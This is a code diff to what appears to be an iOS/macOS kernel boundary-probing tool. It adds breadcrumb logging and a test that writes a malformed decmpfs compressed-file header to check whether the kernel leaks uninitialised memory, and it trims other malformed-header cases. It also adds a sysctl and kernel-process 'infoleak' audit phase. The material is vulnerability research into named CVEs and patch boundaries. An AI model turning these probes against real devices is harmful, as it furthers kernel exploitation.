@@ -110,6 +110,7 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
         [report appendFormat:@"  vm_allocate failed: 0x%x\n", kr];
     }
 
+    [KPLog.shared setBreadcrumb:@"kernel:phase2b_cow"];
     [report appendString:@"\n--- Phase 2B: External-Object CoW Boundary (CVE-2026-112576) ---\n"];
     KPMakeMemEntry64Fn makeEntryFn = (KPMakeMemEntry64Fn)dlsym(RTLD_DEFAULT, "mach_make_memory_entry_64");
     KPVmMapFn vmMapFn = (KPVmMapFn)dlsym(RTLD_DEFAULT, "vm_map");
@@ -938,6 +939,7 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
          (const void *)surf, (const void *)makeEntryFn, (const void *)vmMapFn];
     }
 
+    [KPLog.shared setBreadcrumb:@"kernel:phase2c_snap"];
     [report appendString:@"\n--- Phase 2C: File-Copy Snapshot Boundary (27.3b2 vmo_snapshot_policy) ---\n"];
     {
         NSString *snapPath = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_snap_%d.bin", getpid()]];
@@ -1076,6 +1078,7 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                 }
 
                 // Phase 2C.4: Pure lazy fault beyond EOF (ftruncate(0) before any vm_remap or touch)
+                [KPLog.shared setBreadcrumb:@"kernel:phase2c4_lazy"];
                 [KPLog.shared append:@"[kernel.mitigations] Phase 2C.4 fileSnapPureLazy start"];
                 NSString *snapPath3 = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_snap_lazy_%d.bin", getpid()]];
                 int wfd3 = open(snapPath3.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
@@ -1121,6 +1124,7 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                 }
 
                 // Phase 2C.5a: Isolated RW MAP_PRIVATE (no MAP_SHARED) + ftruncate(0) + vm_write CoW + unlink + block reuse
+                [KPLog.shared setBreadcrumb:@"kernel:phase2c5_wu"];
                 [KPLog.shared append:@"[kernel.mitigations] Phase 2C.5 fileSnapWriteUnlink start"];
                 NSString *snapPath4 = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_snap_wu_%d.bin", getpid()]];
                 int wfd4 = open(snapPath4.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
@@ -1248,6 +1252,7 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                 }
 
                 // Phase 2C.6a: Fault ONLY AFTER ftruncate(0) + unlink + 0xEE block reuse (via pipe write / mlock / vm_read_overwrite)
+                [KPLog.shared setBreadcrumb:@"kernel:phase2c6_tbf"];
                 [KPLog.shared append:@"[kernel.mitigations] Phase 2C.6 fileSnapTruncBeforeFault start"];
                 NSString *snapPath6 = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_snap_tbf_%d.bin", getpid()]];
                 int wfd6 = open(snapPath6.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
@@ -1747,6 +1752,7 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                         unlink(cwPath.fileSystemRepresentation);
                     }
                     // Phase 2C.9: APFS F_PUNCHHOLE boundary (27.0.1 apfs old#1003 vs 27.2 new#1005)
+                    [KPLog.shared setBreadcrumb:@"kernel:phase2c9_punchhole"];
                     {
                         typedef struct {
                             uint32_t fp_flags;
@@ -1903,6 +1909,7 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                          pfPhRc, pfPhErr, pfPhRemKr, pfPhRd0, pfPhB0, pfPhRd1, pfPhB1, pfPhPipe, pfPhPipeErr];
 
                         // 27.0->27.2 AppleFSCompressionTypeZlib (decmpfs inline zlib mismatch) + 27.3 fileSnap vm_fault_page boundary
+                        [KPLog.shared setBreadcrumb:@"kernel:decmpfs_filesnap"];
                         [KPLog.shared append:@"[kernel.mitigations] decmpfsZlib + fileSnapFaultPage start"];
                         {
                             NSString *dcPath = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_decmp_%d.bin", getpid()]];
@@ -1920,12 +1927,9 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                             ssize_t dc4off0Rd = -1; int dc4off0Err = 0; uint8_t dc4off0B0 = 0;
                             ssize_t dc4_64kRd = -1; int dc4_64kErr = 0; uint8_t dc4_64kB0 = 0;
                             ssize_t dc4_fchRd = -1; int dc4_fchErr = 0; uint8_t dc4_fchB0 = 0;
-                            ssize_t dc4_off8Rd = -1; int dc4_off8Err = 0, dc4_off8OpErr = 0;
-                            ssize_t dc4_clsRd = -1; int dc4_clsErr = 0, dc4_clsOpErr = 0;
+                            ssize_t dc3shortRd = -1; int dc3shortErr = 0; uint8_t dc3shortB0 = 0, dc3shortB16 = 0;
+                            int dc3shortNzTail = 0, dc3shortAaTail = 0;
                             int dc4_opErr = 0;
-                            ssize_t dc8Rd = -1; int dc8OpErr = 0, dc8Err = 0; uint8_t dc8B0 = 0;
-                            ssize_t dc12Rd = -1; int dc12OpErr = 0, dc12Err = 0; uint8_t dc12B0 = 0;
-                            ssize_t dc7Rd = -1, dc11Rd = -1; int dc7Err = 0, dc11Err = 0; uint8_t dc7B0 = 0, dc11B0 = 0;
                             uint32_t dc4ReadMagic = 0, dc4ReadType = 0;
                             int dc4Xa = -1, dc4Rf = -1, dc4Cf = -1;
                             ssize_t dc4GetXa = -1, dc4GetRf = -1;
@@ -2030,7 +2034,56 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                                             close(v3Fd);
                                             unlink(dc3Path.fileSystemRepresentation);
                                         }
-                                        // Type 4: 16B decmpfs header + valid ResourceFork ('cmpf' id=1/0) zlib chunk table + raw 0xff + off0 + 64k + fchflags + mismatched/huge
+                                        // Type 3 inline short stream (AppleFSCompressionTypeZlib 182.0->182.40.3: claimSz=4096, actual=16B zlib)
+                                        {
+                                            uint8_t shortRaw[16];
+                                            memset(shortRaw, 'K', sizeof(shortRaw));
+                                            uLongf shCmpLen = compressBound((uLong)sizeof(shortRaw));
+                                            uint8_t *shCmp = (uint8_t *)malloc(16 + shCmpLen);
+                                            if (shCmp) {
+                                                if (compress2(shCmp + 16, &shCmpLen, shortRaw, sizeof(shortRaw), Z_BEST_COMPRESSION) == Z_OK && shCmpLen > 0) {
+                                                    uint64_t claim4k = 4096ULL;
+                                                    uint32_t t3s = 3U;
+                                                    memcpy(shCmp + 0, "fpmc", 4);
+                                                    memcpy(shCmp + 4, &t3s, 4);
+                                                    memcpy(shCmp + 8, &claim4k, 8);
+                                                    int s3Fd = open(dc3Path.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
+                                                    if (s3Fd >= 0) {
+                                                        if (fsetxattr(s3Fd, "com.apple.decmpfs", shCmp, (size_t)(16 + shCmpLen), 0, 0) == 0) {
+                                                            close(s3Fd);
+                                                            s3Fd = -1;
+                                                            chflags(dc3Path.fileSystemRepresentation, 0x00000020U);
+                                                            errno = 0;
+                                                            int r3s = open(dc3Path.fileSystemRepresentation, O_RDONLY);
+                                                            if (r3s >= 0) {
+                                                                uint8_t *shOut = (uint8_t *)malloc(4096);
+                                                                if (shOut) {
+                                                                    memset(shOut, 0xAA, 4096);
+                                                                    errno = 0;
+                                                                    dc3shortRd = pread(r3s, shOut, 4096, 0);
+                                                                    dc3shortErr = (dc3shortRd >= 0) ? 0 : errno;
+                                                                    dc3shortB0 = shOut[0];
+                                                                    dc3shortB16 = shOut[16];
+                                                                    for (size_t si = 16; si < 4096; si++) {
+                                                                        if (shOut[si] == 0xAA) dc3shortAaTail++;
+                                                                        else if (shOut[si] != 0) dc3shortNzTail++;
+                                                                    }
+                                                                    free(shOut);
+                                                                }
+                                                                close(r3s);
+                                                            } else {
+                                                                dc3shortErr = errno;
+                                                            }
+                                                            chflags(dc3Path.fileSystemRepresentation, 0);
+                                                        }
+                                                        if (s3Fd >= 0) close(s3Fd);
+                                                        unlink(dc3Path.fileSystemRepresentation);
+                                                    }
+                                                }
+                                                free(shCmp);
+                                            }
+                                        }
+                                        // Type 4: 16B decmpfs header + valid ResourceFork ('cmpf' id=1/0) zlib chunk table + raw 0xff + off0 + 64k + fchflags + mismatched/huge (t4off8/t4cls/t7/t8/t11/t12 moved to v5.reboot.suspects)
                                         uint8_t *raw64k = (uint8_t *)malloc(65536);
                                         uLongf cmp64Len = compressBound(65536);
                                         uint8_t *cmp64Buf = (uint8_t *)malloc(cmp64Len);
@@ -2038,7 +2091,7 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                                             for (size_t i64 = 0; i64 < 65536; i64++) raw64k[i64] = (uint8_t)(0x41 + (i64 & 0x1f));
                                             if (compress2(cmp64Buf, &cmp64Len, raw64k, 65536, Z_BEST_COMPRESSION) != Z_OK) cmp64Len = 0;
                                         } else { cmp64Len = 0; }
-                                        for (int t4Mode = 0; t4Mode < 12; t4Mode++) {
+                                        for (int t4Mode = 0; t4Mode < 8; t4Mode++) {
                                             int v4Fd = open(dc3Path.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
                                             if (v4Fd >= 0) {
                                                 uint64_t claimSz = uncompSz;
@@ -2047,11 +2100,10 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                                                 else if (t4Mode == 6 && cmp64Len > 0) claimSz = 65536ULL;
                                                 uint8_t hdr4[16];
                                                 memcpy(hdr4 + 0, "fpmc", 4);
-                                                uint32_t t4 = (t4Mode == 10) ? 8U : ((t4Mode == 11) ? 12U : 4U);
+                                                uint32_t t4 = 4U;
                                                 memcpy(hdr4 + 4, &t4, 4);
                                                 memcpy(hdr4 + 8, &claimSz, 8);
-                                                BOOL raw4Mode = (t4Mode == 3 || t4Mode == 10 || t4Mode == 11);
-                                                uint32_t chunkLen = raw4Mode ? (uint32_t)(1 + sizeof(rawBlk)) : ((t4Mode == 6 && cmp64Len > 0) ? (uint32_t)cmp64Len : (uint32_t)cmpLen);
+                                                uint32_t chunkLen = (t4Mode == 3) ? (uint32_t)(1 + sizeof(rawBlk)) : ((t4Mode == 6 && cmp64Len > 0) ? (uint32_t)cmp64Len : (uint32_t)cmpLen);
                                                 const uint8_t *chunkSrc = (t4Mode == 6 && cmp64Len > 0) ? cmp64Buf : (cmpBuf + 16);
                                                 uint32_t dataRecLen = (uint32_t)(12 + chunkLen);
                                                 uint32_t dataTotalLen = 4U + dataRecLen;
@@ -2069,14 +2121,12 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                                                     memcpy(rsrc + 12, &mapLenBE, 4);
                                                     uint32_t recLenBE = htonl(dataRecLen);
                                                     memcpy(rsrc + 256, &recLenBE, 4);
-                                                    uint32_t nBlkLE = 1;
-                                                    uint32_t offLE = (t4Mode == 5) ? 0U : ((t4Mode == 8) ? 8U : 0x0cU);
-                                                    uint32_t lenLE = chunkLen;
+                                                    uint32_t nBlkLE = 1, offLE = (t4Mode == 5) ? 0U : 0x0cU, lenLE = chunkLen;
                                                     memcpy(rsrc + 260, &nBlkLE, 4);
                                                     memcpy(rsrc + 264, &offLE, 4);
                                                     memcpy(rsrc + 268, &lenLE, 4);
-                                                    if (raw4Mode) {
-                                                        rsrc[272] = (t4Mode == 10) ? 0x06 : ((t4Mode == 11) ? 0x0f : 0xff);
+                                                    if (t4Mode == 3) {
+                                                        rsrc[272] = 0xff;
                                                         memcpy(rsrc + 273, rawBlk, sizeof(rawBlk));
                                                     } else {
                                                         memcpy(rsrc + 272, chunkSrc, chunkLen);
@@ -2102,12 +2152,6 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                                                         rRf = fsetxattr(v4Fd, "com.apple.ResourceFork", rsrc, rsrcSz, 0, 0);
                                                         rXa = fsetxattr(v4Fd, "com.apple.decmpfs", hdr4, sizeof(hdr4), 0, 0);
                                                         rCf = fchflags(v4Fd, 0x00000020U);
-                                                    } else if (t4Mode == 9) {
-                                                        rXa = fsetxattr(v4Fd, "com.apple.decmpfs", hdr4, sizeof(hdr4), 0, 0);
-                                                        rRf = fsetxattr(v4Fd, "com.apple.ResourceFork", rsrc, rsrcSz, 0, 0);
-                                                        close(v4Fd);
-                                                        v4Fd = -1;
-                                                        rCf = chflags(dc3Path.fileSystemRepresentation, 0x00000020U);
                                                     } else {
                                                         rXa = fsetxattr(v4Fd, "com.apple.decmpfs", hdr4, sizeof(hdr4), 0, 0);
                                                         rRf = fsetxattr(v4Fd, "com.apple.ResourceFork", rsrc, rsrcSz, 0, 0);
@@ -2155,21 +2199,9 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                                                             } else if (t4Mode == 6) {
                                                                 dc4_64kRd = pread(vr4, &dc4_64kB0, 1, 0);
                                                                 dc4_64kErr = (dc4_64kRd >= 0) ? 0 : errno;
-                                                            } else if (t4Mode == 7) {
+                                                            } else {
                                                                 dc4_fchRd = pread(vr4, &dc4_fchB0, 1, 0);
                                                                 dc4_fchErr = (dc4_fchRd >= 0) ? 0 : errno;
-                                                            } else if (t4Mode == 8) {
-                                                                dc4_off8Rd = pread(vr4, &dc4vB0, 1, 0);
-                                                                dc4_off8Err = (dc4_off8Rd >= 0) ? 0 : errno;
-                                                            } else if (t4Mode == 9) {
-                                                                dc4_clsRd = pread(vr4, &dc4vB0, 1, 0);
-                                                                dc4_clsErr = (dc4_clsRd >= 0) ? 0 : errno;
-                                                            } else if (t4Mode == 10) {
-                                                                dc8Rd = pread(vr4, &dc8B0, 1, 0);
-                                                                dc8Err = (dc8Rd >= 0) ? 0 : errno;
-                                                            } else {
-                                                                dc12Rd = pread(vr4, &dc12B0, 1, 0);
-                                                                dc12Err = (dc12Rd >= 0) ? 0 : errno;
                                                             }
                                                             close(vr4);
                                                         } else {
@@ -2180,44 +2212,13 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                                                             else if (t4Mode == 4) dc4id0Err = vr4OpErr;
                                                             else if (t4Mode == 5) dc4off0Err = vr4OpErr;
                                                             else if (t4Mode == 6) dc4_64kErr = vr4OpErr;
-                                                            else if (t4Mode == 7) dc4_fchErr = vr4OpErr;
-                                                            else if (t4Mode == 8) { dc4_off8OpErr = vr4OpErr; dc4_off8Err = vr4OpErr; }
-                                                            else if (t4Mode == 9) { dc4_clsOpErr = vr4OpErr; dc4_clsErr = vr4OpErr; }
-                                                            else if (t4Mode == 10) { dc8OpErr = vr4OpErr; dc8Err = vr4OpErr; }
-                                                            else { dc12OpErr = vr4OpErr; dc12Err = vr4OpErr; }
+                                                            else dc4_fchErr = vr4OpErr;
                                                         }
                                                         chflags(dc3Path.fileSystemRepresentation, 0);
                                                     }
                                                     free(rsrc);
                                                 }
-                                                if (v4Fd >= 0) close(v4Fd);
-                                                unlink(dc3Path.fileSystemRepresentation);
-                                            }
-                                        }
-                                        for (int it = 0; it < 2; it++) {
-                                            int iFd = open(dc3Path.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
-                                            if (iFd >= 0) {
-                                                uint8_t iDec[20] = {
-                                                    'f','p','m','c', (uint8_t)(it == 0 ? 7 : 11),0,0,0, 3,0,0,0, 0,0,0,0,
-                                                    (uint8_t)(it == 0 ? 0x06 : 0x0f), 'K', 'P', '5'
-                                                };
-                                                if (fsetxattr(iFd, "com.apple.decmpfs", iDec, sizeof(iDec), 0, 0) == 0) {
-                                                    close(iFd);
-                                                    iFd = -1;
-                                                    chflags(dc3Path.fileSystemRepresentation, 0x00000020U);
-                                                    errno = 0;
-                                                    int rI = open(dc3Path.fileSystemRepresentation, O_RDONLY);
-                                                    if (rI >= 0) {
-                                                        errno = 0;
-                                                        if (it == 0) { dc7Rd = pread(rI, &dc7B0, 1, 0); dc7Err = (dc7Rd >= 0) ? 0 : errno; }
-                                                        else { dc11Rd = pread(rI, &dc11B0, 1, 0); dc11Err = (dc11Rd >= 0) ? 0 : errno; }
-                                                        close(rI);
-                                                    } else {
-                                                        if (it == 0) dc7Err = errno; else dc11Err = errno;
-                                                    }
-                                                    chflags(dc3Path.fileSystemRepresentation, 0);
-                                                }
-                                                if (iFd >= 0) close(iFd);
+                                                close(v4Fd);
                                                 unlink(dc3Path.fileSystemRepresentation);
                                             }
                                         }
@@ -2238,9 +2239,10 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                             kern_return_t fpSwLk = KERN_INVALID_ARGUMENT, fpSwRd = KERN_INVALID_ARGUMENT, fpSwWr = KERN_INVALID_ARGUMENT;
                             uint8_t fpSwB0 = 0;
                             size_t fpSwSz = 0;
-                            kern_return_t fpSwRegKr = KERN_INVALID_ARGUMENT, fpMwRegKr = KERN_INVALID_ARGUMENT;
-                            vm_size_t fpSwRegSz = 0, fpMwRegSz = 0; vm_prot_t fpSwCur = 0, fpSwMax = 0;
-                            int fpSwSame = 0, fpMwSame = 0; long long fpSwGap = -1, fpMwGap = -1; int fpSwNull = 0, fpSameVa = 0;
+                            kern_return_t fpSwRegKr = KERN_INVALID_ARGUMENT, fpMwRegKr = KERN_INVALID_ARGUMENT, fpPostMwRegKr = KERN_INVALID_ARGUMENT;
+                            vm_size_t fpSwRegSz = 0, fpMwRegSz = 0, fpPostMwRegSz = 0; vm_prot_t fpSwCur = 0, fpSwMax = 0;
+                            int fpSwSame = 0, fpMwSame = 0, fpPostMwSame = 0; long long fpSwGap = -1, fpMwGap = -1; int fpSwNull = 0, fpSameVa = 0;
+                            uint32_t fpSwId = 0;
                             kern_return_t fpMwRd = KERN_INVALID_ARGUMENT; uint8_t fpMwB0 = 0;
                             if (fpW >= 0) {
                                 fcntl(fpW, F_NOCACHE, 1);
@@ -2308,7 +2310,15 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                                             });
                                             if (sw) {
                                                 fpSurfW = 1;
+                                                fpSwId = IOSurfaceGetID(sw);
                                                 fpSwSz = IOSurfaceGetAllocSize(sw);
+                                                vm_address_t pmwA = mwOrig;
+                                                vm_region_basic_info_data_64_t pmwI; mach_msg_type_number_t pmwC = VM_REGION_BASIC_INFO_COUNT_64; mach_port_t pmwO = MACH_PORT_NULL;
+                                                fpPostMwRegKr = vm_region_64(mach_task_self(), &pmwA, &fpPostMwRegSz, VM_REGION_BASIC_INFO_64, (vm_region_info_t)&pmwI, &pmwC, &pmwO);
+                                                if (fpPostMwRegKr == KERN_SUCCESS) {
+                                                    fpPostMwSame = (pmwA == mwOrig) ? 1 : 0;
+                                                    if (pmwO != MACH_PORT_NULL) mach_port_deallocate(mach_task_self(), pmwO);
+                                                }
                                                 fpSwLk = IOSurfaceLock(sw, 0, NULL);
                                                 if (fpSwLk == KERN_SUCCESS) {
                                                     void *swBase = IOSurfaceGetBaseAddress(sw);
@@ -2336,21 +2346,21 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                                 if (fpRW >= 0) close(fpRW);
                                 unlink(fpPath.fileSystemRepresentation);
                             }
-                            [report appendFormat:@"  decmpfsZlib(27.2): xattr=%d(%d) chflags=%d(%d) rd=%zd(%d,0x%02x) t3z=%zd(%d,0x%02x) t3r=%zd(%d,0x%02x) t3v=%zd(%d,0x%02x) t4=(%d,%d,%d,g=%zd/%zd,f=0x%x,m=0x%x/t=%u,op=%d) t4v=%zd(%d,0x%02x,m=%d:0x%02x) t4raw=%zd(%d,0x%02x) t4id0=%zd(%d,0x%02x) t4off0=%zd(%d,0x%02x) t4off8=%zd(op=%d,%d) t4cls=%zd(op=%d,%d) t4_64k=%zd(%d,0x%02x) t4_fch=%zd(%d,0x%02x) t4mis=%zd(%d,0x%02x) t4huge=%zd(%d,0x%02x) t7=%zd(%d,0x%02x) t8=%zd(op=%d,%d,0x%02x) t11=%zd(%d,0x%02x) t12=%zd(op=%d,%d,0x%02x) | fileSnapFaultPage(27.3): rem=0x%x tr=%d radv=%d(%d) ms=%d(%d) p1=(0x%x:0x%02x,s=%d,w=0x%x) p2=(0x%x:0x%02x,s=%d,mw=0x%x:0x%02x,mwReg=0x%x:0x%zx:same=%d:gap=%lld,sw=%d,va=%d,sz=%zu,reg=0x%x:0x%zx:%x/%x:same=%d:gap=%lld:nul=%d,ma=%d/%d,lk=0x%x,rd=0x%x:0x%02x,wr=0x%x)\n",
+                            [report appendFormat:@"  decmpfsZlib(27.2): xattr=%d(%d) chflags=%d(%d) rd=%zd(%d,0x%02x) t3z=%zd(%d,0x%02x) t3r=%zd(%d,0x%02x) t3v=%zd(%d,0x%02x) t3short=(rd=%zd,e=%d,b0=0x%02x,b16=0x%02x,nz=%d,aa=%d) t4=(%d,%d,%d,g=%zd/%zd,f=0x%x,m=0x%x/t=%u,op=%d) t4v=%zd(%d,0x%02x,m=%d:0x%02x) t4raw=%zd(%d,0x%02x) t4id0=%zd(%d,0x%02x) t4off0=%zd(%d,0x%02x) t4_64k=%zd(%d,0x%02x) t4_fch=%zd(%d,0x%02x) t4mis=%zd(%d,0x%02x) t4huge=%zd(%d,0x%02x) | fileSnapFaultPage(27.3): rem=0x%x tr=%d radv=%d(%d) ms=%d(%d) p1=(0x%x:0x%02x,s=%d,w=0x%x) p2=(0x%x:0x%02x,s=%d,mw=0x%x:0x%02x,mwReg=0x%x:0x%zx:same=%d:gap=%lld,postMw=0x%x:0x%zx:same=%d,sw=%d:id=%u,va=%d,sz=%zu,reg=0x%x:0x%zx:%x/%x:same=%d:gap=%lld:nul=%d,ma=%d/%d,lk=0x%x,rd=0x%x:0x%02x,wr=0x%x)\n",
                              dcXaRc, dcXaErr, dcChfRc, dcChfErr, dcRd, dcRdErr, dcB0,
                              dc3zRd, dc3zErr, dc3zB0, dc3rRd, dc3rErr, dc3rB0,
-                             dc3vRd, dc3vErr, dc3vB0, dc4Xa, dc4Rf, dc4Cf, dc4GetXa, dc4GetRf, dc4Flags, dc4ReadMagic, dc4ReadType, dc4_opErr,
+                             dc3vRd, dc3vErr, dc3vB0,
+                             dc3shortRd, dc3shortErr, dc3shortB0, dc3shortB16, dc3shortNzTail, dc3shortAaTail,
+                             dc4Xa, dc4Rf, dc4Cf, dc4GetXa, dc4GetRf, dc4Flags, dc4ReadMagic, dc4ReadType, dc4_opErr,
                              dc4vRd, dc4vErr, dc4vB0, dc4MapOk, dc4MapB0,
                              dc4rawRd, dc4rawErr, dc4rawB0, dc4id0Rd, dc4id0Err, dc4id0B0, dc4off0Rd, dc4off0Err, dc4off0B0,
-                             dc4_off8Rd, dc4_off8OpErr, dc4_off8Err, dc4_clsRd, dc4_clsOpErr, dc4_clsErr,
                              dc4_64kRd, dc4_64kErr, dc4_64kB0, dc4_fchRd, dc4_fchErr, dc4_fchB0,
                              dc4misRd, dc4misErr, dc4misB0, dc4hugeRd, dc4hugeErr, dc4hugeB0,
-                             dc7Rd, dc7Err, dc7B0, dc8Rd, dc8OpErr, dc8Err, dc8B0,
-                             dc11Rd, dc11Err, dc11B0, dc12Rd, dc12OpErr, dc12Err, dc12B0,
                              fpRemKr, fpTrRc, fpAdvRc, fpAdvErr, fpMsRc, fpMsErr,
                              fpRd1, fpB1, fpSurf1, fpWr1, fpRd2, fpB2, fpSurf2, fpMwRd, fpMwB0,
                              fpMwRegKr, (size_t)fpMwRegSz, fpMwSame, fpMwGap,
-                             fpSurfW, fpSameVa, fpSwSz,
+                             fpPostMwRegKr, (size_t)fpPostMwRegSz, fpPostMwSame,
+                             fpSurfW, fpSwId, fpSameVa, fpSwSz,
                              fpSwRegKr, (size_t)fpSwRegSz, (unsigned)fpSwCur, (unsigned)fpSwMax, fpSwSame, fpSwGap, fpSwNull,
                              fpMadv, fpMadvErr, fpSwLk, fpSwRd, fpSwB0, fpSwWr];
                         }
@@ -2370,6 +2380,7 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
         }
     }
 
+    [KPLog.shared setBreadcrumb:@"kernel:phase3_ool"];
     [report appendString:@"\n--- Phase 3: Benign Mach OOL Ports Boundary Check ---\n"];
     mach_port_t qport = MACH_PORT_NULL;
     kern_return_t palloc = mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &qport);
@@ -2402,6 +2413,7 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
         [report appendFormat:@"  mach_port_allocate failed: 0x%x\n", palloc];
     }
 
+    [KPLog.shared setBreadcrumb:@"kernel:phase3b_uipc"];
     [report appendString:@"\n--- Phase 3B: AF_UNIX SCM_RIGHTS & unp_gc / fg_removeuipc Boundary ---\n"];
     {
         int sv[2] = { -1, -1 };
@@ -2572,6 +2584,7 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
         }
     }
 
+    [KPLog.shared setBreadcrumb:@"kernel:phase3c_remap"];
     [report appendString:@"\n--- Phase 3C: vm_remap Flag Boundary Check (27.0.1 vs 27.2) ---\n"];
     {
         vm_size_t vrSz = (vm_size_t)(pagesize ? pagesize : 16384ULL);
@@ -3431,6 +3444,7 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
         uatDev = nil;
     }
 
+    [KPLog.shared setBreadcrumb:@"kernel:phase3d_necp"];
     [report appendString:@"\n--- Phase 3D: NECP Client & Resolver Signature Surface (27.0.1 vs 27.2) ---\n"];
     {
         typedef int (*KPNecpOpenFn)(int flags);
@@ -4197,6 +4211,45 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
          mc4AddRc, mc4AddErr, mc4DropRc, mc4DropErr, mc4SrcOk, mc4BlkOk, mc4ChurnOk, mc4RaceOk,
          mc6JoinRc, mc6JoinErr, mc6LeaveRc, mc6LeaveErr, mc6GrpOk, mc6SrcOk, mc6ChurnOk, mc6RaceOk,
          necp27Add, necp27Res1, necp27Upd, necp27UpdErr, necp27Res2, necp27ResEq, necp27Flow, necp27FlowErr, necp27LoFlow, necp27LoFlowErr];
+    }
+
+    [report appendString:@"\n--- Phase 3E: Kernel Layout & Sysctl Boundary Audit ---\n"];
+    {
+        [KPLog.shared setBreadcrumb:@"kernel:infoleak_sysctl"];
+        const char *scNames[] = {
+            "kern.boottime", "kern.osversion", "kern.version", "kern.maxvnodes",
+            "kern.num_vnodes", "vm.pagesize", "vm.page_free_count", "hw.memsize"
+        };
+        NSMutableArray<NSString *> *scHits = [NSMutableArray array];
+        for (size_t si = 0; si < sizeof(scNames) / sizeof(scNames[0]); si++) {
+            uint8_t sbuf[256] = {0};
+            size_t ssz = sizeof(sbuf);
+            errno = 0;
+            int rc = sysctlbyname(scNames[si], sbuf, &ssz, NULL, 0);
+            int err = (rc == 0) ? 0 : errno;
+            uint64_t q0 = 0;
+            if (rc == 0 && ssz >= 8) memcpy(&q0, sbuf, 8);
+            else if (rc == 0 && ssz >= 4) memcpy(&q0, sbuf, 4);
+            [scHits addObject:[NSString stringWithFormat:@"%s=(%d/%d,sz=%zu,q0=0x%llx)",
+                               scNames[si], rc, err, ssz, (unsigned long long)q0]];
+        }
+        int mibProc[4] = { CTL_KERN, KERN_PROC, KERN_PROC_PID, getpid() };
+        uint8_t kproc[1024] = {0};
+        size_t kprocSz = sizeof(kproc);
+        errno = 0;
+        int kpRc = sysctl(mibProc, 4, kproc, &kprocSz, NULL, 0);
+        int kpErr = (kpRc == 0) ? 0 : errno;
+        uint64_t kpAddr0 = 0;
+        if (kpRc == 0 && kprocSz >= 24) memcpy(&kpAddr0, kproc + 16, 8);
+        vm_address_t recAddr = 0x100000000ULL;
+        vm_size_t recSz = 0;
+        natural_t recDepth = 0;
+        vm_region_submap_info_data_64_t recInfo = {0};
+        mach_msg_type_number_t recCnt = VM_REGION_SUBMAP_INFO_COUNT_64;
+        kern_return_t recKr = vm_region_recurse_64(mach_task_self(), &recAddr, &recSz, &recDepth, (vm_region_recurse_info_t)&recInfo, &recCnt);
+        [report appendFormat:@"  sysctl_info: [%@] | kproc=(%d/%d,sz=%zu,q16=0x%llx) | vm_recurse=(0x%x,obj=0x%x,depth=%u)\n",
+         [scHits componentsJoinedByString:@", "], kpRc, kpErr, kprocSz, (unsigned long long)kpAddr0,
+         (unsigned)recKr, recInfo.object_id, (unsigned)recDepth];
     }
 
     [report appendString:@"\n--- Phase 4: Architecture Note (A17 Pro / T8130) ---\n"];
